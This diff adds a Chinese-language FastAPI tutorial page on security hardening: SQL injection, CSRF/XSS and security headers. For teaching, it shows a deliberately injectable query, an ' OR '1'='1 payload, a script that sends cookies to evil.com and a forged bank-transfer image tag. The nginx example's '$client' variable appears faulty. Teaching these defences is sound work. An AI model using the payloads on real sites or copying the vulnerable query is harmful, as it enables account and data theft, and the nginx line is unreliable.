@@ -1,0 +1,782 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <title>第29章节：安全加固与防护措施</title>
+    <style>
+        * { margin:0; padding:0; box-sizing:border-box; }
+        body {
+            background: linear-gradient(135deg, #e8f4f8 0%, #d1e9f0 100%);
+            font-family: system-ui, -apple-system, 'Segoe UI', sans-serif;
+            padding: 20px;
+        }
+        .double-border {
+            max-width: 1400px;
+            margin: 0 auto;
+            background: #ffffff;
+            border: 2px solid #f1c40f;
+            border-radius: 24px;
+            box-shadow: 0 20px 30px -15px rgba(0,0,0,0.2), inset 0 1px 0 0 #fff8e0;
+            overflow: hidden;
+        }
+        .container {
+            display: grid;
+            grid-template-columns: 260px minmax(0, 1fr);
+            gap: 0;
+        }
+        .sidebar {
+            background: #fefcf5;
+            border-right: 2px solid #fdebb3;
+            padding: 24px 16px;
+        }
+        .sidebar h3 {
+            font-size: 1.4rem;
+            color: #b45f06;
+            border-left: 5px solid #f39c12;
+            padding-left: 15px;
+            margin-bottom: 25px;
+        }
+        .chapter-list {
+            list-style: none;
+        }
+        .chapter-list li {
+            margin-bottom: 6px;
+        }
+        .chapter-list a {
+            display: block;
+            padding: 8px 12px;
+            text-decoration: none;
+            color: #2c3e50;
+            border-radius: 12px;
+            transition: all 0.2s;
+            font-weight: 500;
+        }
+        .chapter-list a:hover {
+            background: #fdebd0;
+            transform: translateX(3px);
+        }
+        .chapter-list .active {
+            background: #3b82f6;
+            color: white;
+            box-shadow: 0 2px 5px rgba(59,130,246,0.3);
+        }
+        .main-content {
+            padding: 30px 35px;
+            background: white;
+        }
+        .footer-nav {
+            margin-top: 45px;
+            padding-top: 20px;
+            border-top: 2px solid #f0e6d2;
+            display: flex;
+            justify-content: space-between;
+        }
+        .footer-nav a {
+            padding: 8px 24px;
+            background: #f1f5f9;
+            text-decoration: none;
+            color: #1e40af;
+            border-radius: 40px;
+            font-weight: 500;
+            transition: 0.2s;
+        }
+        .footer-nav a:hover {
+            background: #e2e8f0;
+            transform: translateY(-2px);
+        }
+        .wechat-cta {
+            background: linear-gradient(135deg, #3b82f6, #2563eb);
+            border: none;
+            border-radius: 14px;
+            padding: 18px 24px;
+            margin: 24px 0;
+            text-align: center;
+            font-size: 1.15rem;
+            color: #ffffff;
+            font-weight: 700;
+            box-shadow: 0 4px 20px rgba(37, 99, 235, 0.45), 0 1px 3px rgba(0,0,0,0.1);
+            letter-spacing: 0.5px;
+        }
+        .wechat-cta a {
+            color: inherit;
+            text-decoration: none;
+        }
+        .wechat-cta a:hover {
+            text-decoration: underline;
+        }
+        
+        /* 系列课推荐（章节底部相关知识点 + 弹窗） */
+        .kp-reco {
+            margin: 24px 0;
+            padding: 20px 22px;
+            background: linear-gradient(135deg, #fff8ed, #fef3e0);
+            border: 1.5px solid #f5c96b;
+            border-radius: 16px;
+        }
+        .kp-reco-title {
+            font-size: 1.1rem;
+            font-weight: 800;
+            color: #92400e;
+            margin-bottom: 6px;
+            text-align: center;
+        }
+        .kp-reco-sub {
+            font-size: 0.85rem;
+            color: #a16207;
+            margin-bottom: 16px;
+            line-height: 1.5;
+            text-align: center;
+        }
+        .kp-chip-row {
+            display: flex;
+            flex-wrap: wrap;
+            justify-content: center;
+            gap: 10px;
+        }
+        .kp-chip {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 6px;
+            min-width: 260px;
+            max-width: 720px;
+            padding: 14px 22px;
+            background: #ffffff;
+            border: 1.5px solid #f0b429;
+            border-radius: 14px;
+            color: #92400e;
+            cursor: pointer;
+            font-family: inherit;
+            transition: all 0.15s;
+            text-align: center;
+        }
+        .kp-chip:hover {
+            background: #fef3c7;
+            transform: translateY(-1px);
+            box-shadow: 0 6px 16px rgba(240,180,41,0.28);
+        }
+        .kp-chip .chip-kp {
+            font-size: 1.05rem;
+            font-weight: 700;
+            color: #92400e;
+            line-height: 1.4;
+            overflow-wrap: anywhere;
+            word-break: break-word;
+        }
+        .kp-chip .chip-cta {
+            font-size: 0.82rem;
+            color: #b45309;
+            font-weight: 600;
+        }
+        /* 手势图标持续动效：左右往返轻推，连续循环 */
+        .kp-chip .cta-hand {
+            display: inline-block;
+            font-size: 1.8em;
+            margin-right: 10px;
+            vertical-align: middle;
+            animation: hand-tap 1.2s ease-in-out infinite;
+            will-change: transform;
+        }
+        @keyframes hand-tap {
+            0%, 100% { transform: translateX(0); }
+            50%      { transform: translateX(7px); }
+        }
+        /* 文字相对手势下移 3px，视觉中线对齐 */
+        .kp-chip .cta-text {
+            position: relative;
+            top: 3px;
+        }
+        .kp-reco-hint {
+            margin-top: 12px;
+            font-size: 0.82rem;
+            color: #b45309;
+            font-weight: 600;
+        }
+        .kp-reco-reason {
+            margin-top: 16px;
+            background: #f0fdf4;
+            border: 1px solid #bbf7d0;
+            border-left: 3px solid #22c55e;
+            border-radius: 10px;
+            padding: 12px 16px;
+            line-height: 1.7;
+        }
+        .kp-reco-reason .reason-head {
+            font-size: 0.88rem;
+            font-weight: 700;
+            color: #166534;
+            margin-bottom: 6px;
+        }
+        .kp-reco-reason .reason-body {
+            font-size: 0.85rem;
+            color: #166534;
+        }
+        .kp-reco-reason .reason-para {
+            margin-bottom: 8px;
+        }
+        .kp-reco-reason .reason-para:last-child {
+            margin-bottom: 0;
+        }
+        .series-modal {
+            position: fixed;
+            inset: 0;
+            background: rgba(0,0,0,0.5);
+            display: none;
+            align-items: center;
+            justify-content: center;
+            z-index: 9999;
+            padding: 20px;
+        }
+        .series-modal.open { display: flex; }
+        .series-modal-dialog {
+            background: #fff;
+            border-radius: 20px;
+            max-width: 600px;
+            width: 100%;
+            max-height: 85vh;
+            display: flex;
+            flex-direction: column;
+            overflow: hidden;
+            box-shadow: 0 24px 60px rgba(0,0,0,0.3);
+        }
+        .series-modal-header {
+            position: relative;
+            padding: 18px 22px;
+            border-bottom: 1px solid #fdebb3;
+            background: #fffbeb;
+        }
+        .series-modal-header h3 {
+            margin: 0;
+            text-align: center;
+            line-height: 1.4;
+            padding: 0 40px;
+        }
+        .series-modal-kp {
+            display: block;
+            font-size: 1.05rem;
+            color: #92400e;
+            font-weight: 800;
+            overflow-wrap: anywhere;
+            word-break: break-word;
+        }
+        .series-modal-sub {
+            display: block;
+            margin-top: 4px;
+            font-size: 0.78rem;
+            color: #a1917c;
+            font-weight: 400;
+        }
+        .series-modal-close {
+            position: absolute;
+            top: 14px;
+            right: 16px;
+            border: none;
+            background: #fdebb3;
+            color: #92400e;
+            width: 30px;
+            height: 30px;
+            border-radius: 50%;
+            font-size: 1rem;
+            cursor: pointer;
+            font-weight: 700;
+            line-height: 1;
+        }
+        .series-modal-close:hover { background: #f5c96b; }
+        .series-modal-body {
+            padding: 8px 14px;
+            overflow-y: auto;
+        }
+        .series-outcome {
+            margin: 6px 6px 12px;
+            background: #f0fdf4;
+            border: 1px solid #bbf7d0;
+            border-left: 3px solid #22c55e;
+            border-radius: 10px;
+            padding: 12px 14px;
+            line-height: 1.6;
+        }
+        .series-outcome .series-outcome-head {
+            font-size: 0.85rem;
+            font-weight: 700;
+            color: #166534;
+            margin-bottom: 4px;
+        }
+        .series-outcome .series-outcome-body {
+            font-size: 0.85rem;
+            color: #166534;
+        }
+        .series-title-item {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            padding: 11px 12px;
+            border-radius: 10px;
+            cursor: pointer;
+            transition: background 0.15s;
+            border-bottom: 1px dashed #f5e6c8;
+        }
+        .series-title-item:last-child { border-bottom: none; }
+        .series-title-item:hover { background: #fff7e0; }
+        .series-title-item .idx {
+            flex-shrink: 0;
+            width: 24px;
+            height: 24px;
+            border-radius: 50%;
+            background: #fef3c7;
+            color: #b45309;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 0.75rem;
+            font-weight: 700;
+        }
+        .series-title-item .t {
+            flex: 1;
+            min-width: 0;
+            font-size: 0.92rem;
+            color: #2c3e50;
+            font-weight: 500;
+            line-height: 1.35;
+        }
+        .series-title-item .tag {
+            flex-shrink: 0;
+            font-size: 0.7rem;
+            color: #16a34a;
+            background: #dcfce7;
+            border-radius: 6px;
+            padding: 2px 7px;
+            font-weight: 700;
+        }
+        .series-title-item .lvl {
+            flex-shrink: 0;
+            font-size: 0.72rem;
+            font-weight: 700;
+            padding: 2px 8px;
+            border-radius: 999px;
+            margin-left: 4px;
+            white-space: nowrap;
+        }
+        .series-title-item .lvl-intro { color: #15803d; background: #dcfce7; }
+        .series-title-item .lvl-adv { color: #1d4ed8; background: #dbeafe; }
+        .series-title-item .lvl-prac { color: #c2410c; background: #ffedd5; }
+        .series-title-item .copy-icon { color: #d1a24a; font-size: 0.9rem; flex-shrink: 0; }
+        .series-modal-footer {
+            padding: 16px 22px;
+            border-top: 1px solid #fdebb3;
+            background: #fffbeb;
+            text-align: center;
+        }
+        .series-copy-all {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            width: 100%;
+            padding: 12px;
+            background: linear-gradient(135deg, #16a34a, #15803d);
+            color: #fff;
+            border: none;
+            border-radius: 999px;
+            font-weight: 700;
+            font-size: 1rem;
+            cursor: pointer;
+            margin-bottom: 12px;
+            font-family: inherit;
+            box-shadow: 0 4px 14px rgba(22,163,74,0.35);
+            transition: all 0.15s;
+        }
+        .series-copy-all:hover {
+            transform: translateY(-1px);
+            box-shadow: 0 8px 20px rgba(22,163,74,0.45);
+            filter: brightness(1.06);
+        }
+        .series-copy-all svg {
+            flex: 0 0 auto;
+        }
+        .series-buy-lead {
+            font-weight: 700;
+            font-size: 0.92rem;
+            color: #c2410c;
+        }
+        .series-buy-note {
+            margin-top: 8px;
+            font-size: 0.8rem;
+            color: #a16207;
+        }
+        .copy-toast {
+            position: fixed;
+            left: 50%;
+            bottom: 40px;
+            transform: translateX(-50%) translateY(20px);
+            background: #1f2937;
+            color: #fff;
+            padding: 10px 22px;
+            border-radius: 999px;
+            font-size: 0.9rem;
+            opacity: 0;
+            transition: all 0.25s;
+            pointer-events: none;
+            z-index: 10000;
+            max-width: 86vw;
+            box-shadow: 0 8px 24px rgba(0,0,0,0.3);
+        }
+        .copy-toast.show { opacity: 1; transform: translateX(-50%) translateY(0); }
+
+        h2 { color: #1e3a8a; border-left: 6px solid #f59e0b; padding-left: 15px; margin: 20px 0 15px; }
+        h3 { color: #2c3e50; margin: 20px 0 10px; }
+        h4 { color: #555; margin: 18px 0 8px; font-size: 1.05em; border-left: 3px solid #ccc; padding-left: 10px; }
+        p { margin-bottom: 14px; }
+        ul, ol { margin-bottom:14px; padding-left:1.5em; }
+        li { margin-bottom:6px; }
+        strong { color: #b45f06; }
+        code {
+            background: #fef9c3; color: #92400e; font-family: 'JetBrains Mono', 'Consolas', monospace;
+            padding: 1px 7px; border-radius: 4px; font-size: 0.9em;
+        }
+        pre {
+            background: #2d2f36; color: #f8f8f2; padding: 15px; border-radius: 12px;
+            overflow-x: auto; font-family: 'JetBrains Mono', monospace; margin: 15px 0;
+        }
+        pre code {
+            background: none; color: inherit; padding: 0; border-radius: 0; font-size: inherit;
+        }
+        table {
+            width: 100%; border-collapse: collapse; margin: 15px 0; background: #fefce8;
+        }
+        th, td {
+            border: 1px solid #fcd34d; padding: 10px; text-align: left;
+        }
+        th { background: #fffbeb; }
+        .tip, .warning, .highlight {
+            padding: 12px 18px; border-radius: 16px; margin: 15px 0;
+        }
+        .tip { background: #e0f2fe; border-left: 6px solid #0ea5e9; }
+        .warning { background: #fee2e2; border-left: 6px solid #ef4444; }
+        .highlight { background: #fef9c3; border: 1px solid #facc15; }
+        .experience-tips {
+            list-style: none; padding: 12px 18px; margin: 15px 0;
+            background: #f0fdf4; border-left: 6px solid #22c55e;
+            border-radius: 16px;
+        }
+        .experience-tips li {
+            margin-bottom: 10px; padding-left: 8px;
+        }
+        .experience-tips li:last-child { margin-bottom: 0; }
+        .diagram { text-align: center; margin: 22px 0; overflow-x: auto; }
+        .diagram svg { max-width: 100%; height: auto; }
+        @media (max-width: 860px) {
+            .container { grid-template-columns: 1fr; }
+            .sidebar { border-right: none; border-bottom: 2px solid #fdebb3; }
+            .main-content { padding: 22px 16px; }
+        }
+    </style>
+    <script async src="https://cdn.jsdelivr.net/npm/mathjax@3/es5/tex-mml-chtml.js"></script>
+</head>
+<body>
+
+<div class="double-border">
+<div class="container">
+    <div class="sidebar">
+        <h3>📚 课程目录</h3>
+        <ul class="chapter-list">
+            <li><a href="01.html">第1章节：异步Web框架演进与FastAPI定位</a></li>
+<li><a href="02.html">第2章节：类型提示与Pydantic模型基础</a></li>
+<li><a href="03.html">第3章节：路径操作装饰器与请求方法</a></li>
+<li><a href="04.html">第4章节：依赖注入机制与生命周期</a></li>
+<li><a href="05.html">第5章节：异步特性与并发处理</a></li>
+<li><a href="06.html">第6章节：OpenAPI规范与自动文档生成</a></li>
+<li><a href="07.html">第7章节：请求体处理与数据校验</a></li>
+<li><a href="08.html">第8章节：响应模型与序列化策略</a></li>
+<li><a href="09.html">第9章节：错误处理与自定义异常</a></li>
+<li><a href="10.html">第10章节：中间件机制与请求拦截</a></li>
+<li><a href="11.html">第11章节：路由与APIRouter模块化</a></li>
+<li><a href="12.html">第12章节：配置管理与环境变量</a></li>
+<li><a href="13.html">第13章节：异步数据库集成SQLAlchemy</a></li>
+<li><a href="14.html">第14章节：认证与授权方案实现</a></li>
+<li><a href="15.html">第15章节：后台任务与任务队列</a></li>
+<li><a href="16.html">第16章节：WebSocket实时通信</a></li>
+<li><a href="17.html">第17章节：缓存策略与Redis集成</a></li>
+<li><a href="18.html">第18章节：测试驱动开发与pytest</a></li>
+<li><a href="19.html">第19章节：RESTful API设计原则与实现</a></li>
+<li><a href="20.html">第20章节：文件上传与处理优化</a></li>
+<li><a href="21.html">第21章节：日志系统与监控接入</a></li>
+<li><a href="22.html">第22章节：数据库迁移与Alembic实战</a></li>
+<li><a href="23.html">第23章节：异步HTTP客户端与外部API调用</a></li>
+<li><a href="24.html">第24章节：性能调优与并发压力测试</a></li>
+<li><a href="25.html">第25章节：微服务架构与FastAPI服务拆分</a></li>
+<li><a href="26.html">第26章节：Docker容器化部署与编排</a></li>
+<li><a href="27.html">第27章节：CI/CD流水线集成</a></li>
+<li><a href="28.html">第28章节：API网关与限流熔断</a></li>
+<li><a href="29.html" class="active">第29章节：安全加固与防护措施</a></li>
+<li><a href="30.html">第30章节：大型项目全流程实践</a></li>
+        </ul>
+    </div>
+    <div class="main-content">
+        <h2>第29章节：安全加固与防护措施</h2>
+        <h3>29.1 SQL注入防护</h3>
+<p>咱们讲到系统拔高阶段，安全这块儿是绕不过去的。我先说句实在话：很多同学写 FastAPI 项目，前面二十几章的路由、依赖注入、Pydantic 校验都玩得挺溜，一到安全就习惯性地“先跑通再说”。结果上线没多久，数据库被人拖走，追查下来往往就是一句 <code>f&quot;SELECT * FROM users WHERE name = '{name}'&quot;</code> 惹的祸。SQL 注入这东西，从 1998 年火到现在，依然是 OWASP Top 10 的常客，原因就一个——它太好用了，好用到现在还有人这么写。</p>
+<p>先说清楚原理。所谓 SQL 注入，就是<strong>用户输入被当成 SQL 代码的一部分执行了</strong>。你本来想拼一个查询条件，用户却塞进来一段 <code>' OR '1'='1</code>，拼接之后整个语句的逻辑就被改写了。举个最典型的例子：</p>
+<pre><code class="language-python"># 反面教材，千万别这么写
+@app.get(&quot;/users&quot;)
+async def get_user(name: str):
+    sql = f&quot;SELECT * FROM users WHERE name = '{name}'&quot;
+    result = await db.execute(sql)
+    return result.fetchall()</code></pre>
+<p>如果请求是 <code>/users?name=' OR '1'='1</code>，拼出来的语句变成 <code>WHERE name = '' OR '1'='1'</code>，条件恒真，整张表就全暴露了。更狠的还能用 <code>UNION SELECT</code> 把别的表数据带出来，甚至通过报错信息做盲注。你看，这不是理论，是真实发生过无数次的事故。</p>
+<p>那 FastAPI 里怎么防？核心就一句话：<strong>永远不要用字符串拼接构造 SQL，参数化查询是底线</strong>。</p>
+<p>如果你用的是 SQLAlchemy，标准做法是让 ORM 或者 <code>text()</code> 配合绑定参数来处理：</p>
+<pre><code class="language-python">from sqlalchemy import text
+
+@app.get(&quot;/users&quot;)
+async def get_user(name: str):
+    # 用 :name 占位，参数通过字典传入，由驱动负责转义
+    stmt = text(&quot;SELECT * FROM users WHERE name = :name&quot;)
+    result = await db.execute(stmt, {&quot;name&quot;: name})
+    return result.fetchall()</code></pre>
+<p>注意这里的区别：<code>:name</code> 是<strong>绑定参数占位符</strong>，传进去的值只会被当作数据，绝不会被解析成 SQL 语法。数据库驱动在底层做了转义和类型处理，注入的路就堵死了。</p>
+<p>如果你用的是异步的 <code>asyncpg</code>，占位符是 <code>$1</code>、<code>$2</code> 这种，写法类似 <code>await conn.fetch(&quot;SELECT * FROM users WHERE name = $1&quot;, name)</code>。如果你用的是 <code>aiomysql</code>，就是 <code>%s</code>。<strong>具体占位符风格取决于驱动，以官方文档为准</strong>，但思路完全一致：语句模板和数据分离。</p>
+<p>再补充几个实战中容易踩的坑：</p>
+<ul>
+<li><strong>动态排序字段</strong>：<code>ORDER BY</code> 后面没法用绑定参数，很多同学就偷懒直接拼接。正确做法是维护一个白名单，只允许 <code>[&quot;id&quot;, &quot;created_at&quot;, &quot;name&quot;]</code> 这些固定字段，用户传了别的直接拒绝。</li>
+<li><strong>LIKE 查询</strong>：<code>WHERE name LIKE :kw</code> 是安全的，但记得自己在参数里加 <code>%</code>，别在 SQL 里拼。</li>
+<li><strong>表名、列名动态化</strong>：这类场景参数化救不了你，只能白名单校验。</li>
+<li><strong>ORM 的 <code>raw()</code> / <code>execute()</code></strong>：SQLAlchemy 里 <code>session.execute(text(...))</code> 是安全的，但 <code>.exec_driver_sql()</code> 如果你拼了字符串就危险了，务必检查。</li>
+</ul>
+<div class="highlight">提醒一句：Pydantic 的类型校验能挡住一部分脏数据，但它<strong>不是</strong> SQL 注入的防护手段。<code>name: str</code> 照样能传 <code>' OR '1'='1</code>，别把希望寄托在校验模型上。</div>
+<p>最后给你一个自查清单，上线前过一遍：</p>
+<table>
+<tr><th>检查项</th><th>正确做法</th></tr>
+<tr><td>查询条件</td><td>一律用绑定参数，禁止 f-string 拼接</td></tr>
+<tr><td>排序/分页字段</td><td>白名单枚举，禁止直接拼接</td></tr>
+<tr><td>原生 SQL</td><td>用 <code>text()</code> + 参数字典，别用 driver 层字符串拼接</td></tr>
+<tr><td>报错信息</td><td>生产环境关掉详细 SQL 报错，防止报错注入</td></tr>
+</table>
+<h3>29.2 CSRF与XSS防御</h3>
+<p>这一节咱们聊两个“老熟人”：CSRF 和 XSS。它们名字像，但攻击路径完全不同，很多同学容易混。我先帮你把概念掰清楚。</p>
+<p><strong>XSS（跨站脚本）</strong> 是攻击者把恶意脚本注入到你的页面里，让<strong>别的用户</strong>的浏览器执行。比如评论区有人发了一段 <code>&lt;script&gt;document.location='http://evil.com?c='+document.cookie&lt;/script&gt;</code>，如果前端直接把它当 HTML 渲染，每个看到这条评论的用户 cookie 就被偷走了。XSS 的本质是<strong>输出未转义</strong>。</p>
+<p><strong>CSRF（跨站请求伪造）</strong> 则是攻击者诱导已登录的用户，在<strong>不知情</strong>的情况下向你的站点发起请求。比如你在 bank.com 登录着，然后点开一个恶意页面，页面里藏了一个 <code>&lt;img src=&quot;https://bank.com/transfer?to=attacker&amp;amount=1000&quot;&gt;</code>，浏览器会自动带上 bank.com 的 cookie，转账请求就这么被触发了。CSRF 的本质是<strong>请求来源不可信 + 凭据自动携带</strong>。</p>
+<p>先看 XSS。在 FastAPI 里，XSS 的防护其实分两层：</p>
+<p>第一层，<strong>输出转义</strong>。如果你的 API 返回的是 JSON，前端用 React/Vue 这类框架，它们默认会对插值内容做转义，风险相对小。但如果你返回的是 HTML 片段，或者前端用了 <code>v-html</code> / <code>dangerouslySetInnerHTML</code>，那就必须自己做转义。Python 里可以用 <code>html.escape()</code>：</p>
+<pre><code class="language-python">import html
+
+@app.get(&quot;/comment&quot;)
+async def get_comment(text: str):
+    # 转义后再返回给前端渲染
+    return {&quot;safe_text&quot;: html.escape(text)}</code></pre>
+<p>第二层，<strong>输入过滤 + 内容安全策略</strong>。对于明显带 <code>&lt;script&gt;</code> 的输入，可以在 Pydantic 校验阶段就拒绝，但别指望黑名单能挡住所有变种（<code>&lt;img onerror&gt;</code>、<code>javascript:</code> 伪协议等）。真正靠谱的是后面要讲的 CSP 安全头。</p>
+<p>再看 CSRF。FastAPI 默认是<strong>无状态</strong>的，如果你用 JWT 放在 <code>Authorization</code> 头里，那天然免疫 CSRF——因为浏览器不会自动给自定义请求头赋值。但如果你用的是 <strong>cookie 会话</strong>，就必须防。常见方案有两种：</p>
+<ul>
+<li><strong>SameSite Cookie</strong>：给会话 cookie 设 <code>SameSite=Lax</code> 或 <code>Strict</code>，跨站请求就不会带上它。这是目前最简单有效的防线。</li>
+<li><strong>CSRF Token</strong>：服务端下发一个随机 token，前端在提交表单时放在请求头或表单字段里，服务端比对。FastAPI 生态里常用 <code>fastapi-csrf-protect</code> 这类库，它会自动帮你生成和校验。</li>
+</ul>
+<p>我个人的经验是：<strong>新项目优先用 JWT + Authorization 头</strong>，能省掉一大半 CSRF 的麻烦；如果非要用 cookie 会话，<code>SameSite=Lax</code> 加 CSRF token 双保险，别只靠一种。</p>
+<p>下面这张图帮你理清两种攻击的路径差异：</p>
+<div class="diagram">
+<svg viewBox="0 0 800 260" xmlns="http://www.w3.org/2000/svg">
+  <rect x="20" y="20" width="760" height="220" rx="12" fill="#F7F9FC" stroke="#4A90D9" stroke-width="2"/>
+  <text x="400" y="52" text-anchor="middle" fill="#1A3A5C" font-size="18" font-weight="bold">XSS 与 CSRF 攻击路径对比</text>
+  <rect x="50" y="80" width="180" height="60" rx="8" fill="#FFF3E0" stroke="#EF6C00" stroke-width="1.5"/>
+  <text x="140" y="106" text-anchor="middle" fill="#EF6C00" font-size="14" font-weight="bold">攻击者注入脚本</text>
+  <text x="140" y="126" text-anchor="middle" fill="#8A5A00" font-size="12">XSS 路径</text>
+  <rect x="290" y="80" width="180" height="60" rx="8" fill="#E8F4E8" stroke="#2E7D32" stroke-width="1.5"/>
+  <text x="380" y="106" text-anchor="middle" fill="#2E7D32" font-size="14" font-weight="bold">受害者浏览器</text>
+  <text x="380" y="126" text-anchor="middle" fill="#2E7D32" font-size="12">执行恶意脚本</text>
+  <rect x="530" y="80" width="200" height="60" rx="8" fill="#FDE8E8" stroke="#C62828" stroke-width="1.5"/>
+  <text x="630" y="106" text-anchor="middle" fill="#C62828" font-size="14" font-weight="bold">Cookie/数据泄露</text>
+  <text x="630" y="126" text-anchor="middle" fill="#C62828" font-size="12">输出未转义导致</text>
+  <line x1="230" y1="110" x2="290" y2="110" stroke="#888" stroke-width="1.5"/>
+  <line x1="470" y1="110" x2="530" y2="110" stroke="#888" stroke-width="1.5"/>
+  <rect x="50" y="170" width="180" height="50" rx="8" fill="#FFF3E0" stroke="#EF6C00" stroke-width="1.5"/>
+  <text x="140" y="200" text-anchor="middle" fill="#EF6C00" font-size="13" font-weight="bold">恶意页面诱导点击</text>
+  <rect x="290" y="170" width="180" height="50" rx="8" fill="#E8F4E8" stroke="#2E7D32" stroke-width="1.5"/>
+  <text x="380" y="200" text-anchor="middle" fill="#2E7D32" font-size="13" font-weight="bold">浏览器自动带 Cookie</text>
+  <rect x="530" y="170" width="200" height="50" rx="8" fill="#FDE8E8" stroke="#C62828" stroke-width="1.5"/>
+  <text x="630" y="200" text-anchor="middle" fill="#C62828" font-size="13" font-weight="bold">伪造请求成功</text>
+  <line x1="230" y1="195" x2="290" y2="195" stroke="#888" stroke-width="1.5"/>
+  <line x1="470" y1="195" x2="530" y2="195" stroke="#888" stroke-width="1.5"/>
+</svg>
+</div>
+<p>避坑指南给你几条：</p>
+<ul>
+<li>前端渲染富文本时，别图省事用 <code>innerHTML</code>，用成熟的 sanitizer 库（如 DOMPurify）。</li>
+<li>别把敏感信息（尤其是 token）放在 <code>localStorage</code>，XSS 一旦成功就能直接读。</li>
+<li>CSRF token 要绑定会话，且<strong>一次性或短时效</strong>，别一个 token 用到天荒地老。</li>
+<li>用 cookie 会话时，<code>HttpOnly</code> 和 <code>Secure</code> 属性一定要开，前者防 XSS 读 cookie，后者只在 HTTPS 下传输。</li>
+</ul>
+<h3>29.3 HTTPS与安全头配置</h3>
+<p>前面两节讲的都是应用层的防护，这一节咱们把视角拉高，聊传输层和响应头。很多同学觉得“HTTPS 是运维的事，跟我写 FastAPI 的没关系”，这想法得改。安全是分层的，应用层做得再好，如果流量在明文里裸奔，中间人一抓包，密码、token 全暴露。</p>
+<p>先说 HTTPS。FastAPI 本身跑在 Uvicorn 上，Uvicorn 默认是 HTTP。生产环境的标准做法是<strong>在前面挂一层反向代理</strong>（Nginx、Traefik、Caddy 都行）来终结 TLS，FastAPI 只管应用逻辑。这样证书管理、TLS 版本协商都交给代理，省心。Nginx 里配个证书大致是这样（具体路径以你的证书为准）：</p>
+<pre><code class="language-nginx">server {
+    listen 443 ssl;
+    server_name example.com;
+
+    ssl_certificate     /etc/ssl/certs/example.crt;
+    ssl_certificate_key /etc/ssl/private/example.key;
+    ssl_protocols       TLSv1.2 TLSv1.3;
+
+    location / {
+        proxy_pass http://127.0.0.1:8000;
+        proxy_set_header X-Forwarded-Proto $scheme;
+        proxy_set_header X-Forwarded-For $client;
+    }
+}</code></pre>
+<p>这里有个关键细节：<code>X-Forwarded-Proto</code>。因为 FastAPI 在代理后面，它看到的是 HTTP 请求，如果你要生成绝对 URL（比如重定向、发邮件里的链接），得让 Uvicorn 知道真实协议。启动时加 <code>--proxy-headers --forwarded-allow-ips=&quot;*&quot;</code>（生产环境把 <code>*</code> 换成代理的真实 IP），它就会信任这个头。<strong>注意，<code>forwarded-allow-ips</code> 别图省事写 <code>*</code> 就上线</strong>，否则外部伪造 <code>X-Forwarded-For</code> 就能绕过你的 IP 限流。</p>
+<p>然后是安全响应头。这些头是服务端告诉浏览器“该怎么保护我”的指令，配好了能挡掉一大类攻击。在 FastAPI 里，最优雅的方式是用中间件统一加：</p>
+<pre><code class="language-python">from starlette.middleware.base import BaseHTTPMiddleware
+from starlette.requests import Request
+
+class SecurityHeadersMiddleware(BaseHTTPMiddleware):
+    async def dispatch(self, request: Request, call_next):
+        response = await call_next(request)
+        response.headers[&quot;X-Content-Type-Options&quot;] = &quot;nosniff&quot;
+        response.headers[&quot;X-Frame-Options&quot;] = &quot;DENY&quot;
+        response.headers[&quot;Referrer-Policy&quot;] = &quot;strict-origin-when-cross-origin&quot;
+        response.headers[&quot;Strict-Transport-Security&quot;] = &quot;max-age=31536000; includeSubDomains&quot;
+        response.headers[&quot;Content-Security-Policy&quot;] = &quot;default-src 'self'&quot;
+        return response</code></pre>
+<p>咱们逐个说下这几个头的作用：</p>
+<table>
+<tr><th>响应头</th><th>作用</th><th>推荐值</th></tr>
+<tr><td><code>Strict-Transport-Security</code> (HSTS)</td><td>强制浏览器后续只用 HTTPS 访问</td><td><code>max-age=31536000; includeSubDomains</code></td></tr>
+<tr><td><code>Content-Security-Policy</code> (CSP)</td><td>限制页面能加载哪些资源，防 XSS</td><td>从 <code>default-src 'self'</code> 起步，按需放宽</td></tr>
+<tr><td><code>X-Frame-Options</code></td><td>防点击劫持（iframe 嵌套）</td><td><code>DENY</code> 或 <code>SAMEORIGIN</code></td></tr>
+<tr><td><code>X-Content-Type-Options</code></td><td>禁止浏览器 MIME 嗅探</td><td><code>nosniff</code></td></tr>
+<tr><td><code>Referrer-Policy</code></td><td>控制 Referer 泄露多少信息</td><td><code>strict-origin-when-cross-origin</code></td></tr>
+</table>
+<div class="tip">特别提醒：CSP 是最强也最容易“配崩”的头。一上来就写死 <code>default-src 'self'</code>，可能把你用的 CDN、内联样式、第三方统计全挡了，页面直接白屏。我的建议是<strong>先在报告模式（<code>Content-Security-Policy-Report-Only</code>）下跑一段时间</strong>，收集违规报告，再逐步收紧，别一上线就严格模式。</div>
+<p>再给你几个实战中的坑：</p>
+<ul>
+<li><strong>HSTS 一旦下发，浏览器会记住 max-age 那么久</strong>，如果你证书还没配好就下发，用户可能连 HTTP 都回不去了。上线前确认 HTTPS 稳定。</li>
+<li><strong>本地开发别开 HSTS</strong>，否则 <code>localhost</code> 都可能被强制跳 HTTPS，调试很痛苦。用环境变量区分。</li>
+<li>反向代理和 FastAPI 都可能加头，注意别重复，以代理层统一加更省事。</li>
+<li>如果你用 Swagger UI（<code>/docs</code>），CSP 太严会加载不出，生产环境建议关掉文档路由或单独放宽。</li>
+</ul>
+<p>到这儿，三块内容就串起来了：SQL 注入守住数据层，CSRF/XSS 守住应用与浏览器交互层，HTTPS 和安全头守住传输与浏览器策略层。安全的思路从来不是“找一个银弹”，而是<strong>每一层都假设下一层会失守，然后各自把门看好</strong>。你写业务代码时多想一步“这个输入如果被恶意构造会怎样”，很多事故其实就挡在门外了。</p>
+        <div class="highlight"><p><strong>本章节小结：</strong>到这儿，三块内容就串起来了：SQL 注入守住数据层，CSRF/XSS 守住应用与浏览器交互层，HTTPS 和安全头守住传输与浏览器策略层。安全的思路从来不是“找一个银弹”，而是<strong>每一层都假设下一层会失守，然后各自把门看好</strong>。你写业务代码时多想一步“这个输入如果被恶意构造会怎样”，很多事故其实就挡在门外了。</p></div>
+        <div class="kp-reco">
+        <div class="kp-reco-title">📚 本章节相关系列课推荐</div>
+        <div class="kp-chip-row">
+            <button type="button" class="kp-chip" data-idx="0"><span class="chip-kp">《FastAPI接口安全防护与攻击拦截实战演练》</span><span class="chip-cta"><span class="cta-hand">👉</span><span class="cta-text">点击查看系列课的20门课程标题</span></span></button>
+        </div>
